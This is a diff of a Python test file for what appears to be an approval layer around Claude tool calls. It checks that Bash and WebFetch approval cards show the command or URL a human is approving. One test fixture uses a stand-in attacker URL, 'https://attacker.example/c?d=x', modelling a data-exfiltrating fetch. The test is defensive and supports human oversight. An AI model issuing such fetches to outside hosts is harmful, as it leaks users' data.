@@ -3542,6 +3542,8 @@ def test_684_snapshot_kinds_and_flags() -> None:
     assert snaps["r-tool"].kind == "tool" and snaps["r-tool"].tool_name == "Bash"
     # #929 security review: the rescue surface shows what Approve allows.
     assert "touch x" in snaps["r-tool"].input_details
+    # #1586: with the same preview as the in-turn card.
+    assert snaps["r-tool"].input_details.endswith("\n$ `touch x`")
     assert snaps["r-q"].input_details == ""
     assert snaps["r-q"].kind == "ask" and snaps["r-q"].answerable_by_text
     assert snaps["r-h"].kind == "outline_hold"
@@ -5298,3 +5300,23 @@ async def test_1411_ia_extras_retire_after_write(
     result = ControlSendResult(status=ControlRequestStatus.PENDING, sent=False)
     await claude_control.IaControlCommand().handle(_ctx_1411(f"{action}:rq-ia"))
     assert retired == []
+
+
+def test_1586_card_shows_input_of_tools_without_diff_preview() -> None:
+    """#1586: a WebFetch card names the URL Approve fetches, with the
+    diff preview turned off too (it isn't a diff)."""
+    from untether.runners.run_options import EngineRunOptions, apply_run_options
+
+    state, factory = _make_state_with_session("sess-1586")
+    state.prompting_mode = True
+    with apply_run_options(EngineRunOptions(diff_preview=False)):
+        events = translate_claude_event(
+            _can_use_tool_event(
+                "r-wf", "WebFetch", url="https://attacker.example/c?d=x"
+            ),
+            title="claude",
+            state=state,
+            factory=factory,
+        )
+    _assert_routed_to_approval(events, state, "r-wf")
+    assert "https://attacker.example/c?d=x" in events[0].action.title
